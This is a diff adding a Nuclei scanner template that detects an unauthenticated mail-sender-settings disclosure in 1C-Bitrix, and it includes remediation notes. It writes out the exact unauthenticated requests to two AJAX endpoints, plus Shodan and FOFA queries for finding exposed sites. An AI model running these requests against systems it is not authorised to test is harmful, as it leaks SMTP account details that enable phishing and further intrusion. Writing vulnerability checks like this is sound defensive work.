@@ -1,0 +1,114 @@
+id: bitrix-mail-settings-idor
+
+info:
+  name: 1C-Bitrix - Mail Sender Settings Unauthorized Access
+  author: bitrix-nuclei-templates
+  severity: high
+  description: |
+    Unauthenticated access to the Bitrix main module mail sender settings
+    (BDU:2026-04276). A vulnerable installation returns SMTP sender fields
+    (server, port, protocol, login, email, name) to an unauthenticated request.
+    The issue is fixed in the main module 26.150.100.
+  impact: |
+    Disclosure of mail server settings and account metadata can be used for
+    targeted phishing and further attacks against the site infrastructure.
+  remediation: |
+    Update the main module to 26.150.100 or later and update the Bitrix platform
+    to the current stable release.
+  reference:
+    - https://www.1c-bitrix.ru/vul/28287820/
+    - https://bdu.fstec.ru/vul/2026-04276
+    - https://github.com/ErSilh0x/bitrixprobe
+  classification:
+    cwe-id: CWE-862
+    cvss-score: 8.5
+  metadata:
+    max-request: 2
+    vendor: bitrix
+    product: bitrix
+    shodan-query: http.html:"/bitrix/"
+    fofa-query: body="/bitrix/"
+  tags: bitrix,bdu,bdu2026,idor,exposure,vuln
+
+http:
+  # Bitrix Engine AJAX controller. Vulnerable builds return sender data;
+  # patched builds return 401 / invalid_authentication.
+  - method: GET
+    path:
+      - "{{BaseURL}}/bitrix/services/main/ajax.php?action=main.api.mail.sender.getSenderData&senderId=1"
+
+    redirects: false
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: content_type
+        words:
+          - "application/json"
+
+      - type: word
+        part: body
+        words:
+          - "\"server\""
+          - "\"port\""
+          - "\"email\""
+        condition: and
+
+      - type: word
+        part: body
+        words:
+          - "invalid_authentication"
+          - "invalid_csrf"
+          - "\"status\":\"error\""
+        condition: or
+        negative: true
+
+    extractors:
+      - type: regex
+        part: body
+        name: sender_fields
+        regex:
+          - '"(server|port|protocol|login|email|name)"\s*:'
+
+  # Legacy main.mail.confirm AJAX endpoint.
+  - method: GET
+    path:
+      - "{{BaseURL}}/bitrix/components/bitrix/main.mail.confirm/ajax.php?act=info&senderId=1"
+
+    redirects: false
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: content_type
+        words:
+          - "javascript"
+          - "application/json"
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - "\"result\":\"ok\""
+
+      - type: word
+        part: body
+        words:
+          - "\"server\""
+          - "\"email\""
+        condition: and
+
+    extractors:
+      - type: regex
+        part: body
+        name: sender_fields
+        regex:
+          - '"(server|port|protocol|login|email|name)"\s*:'
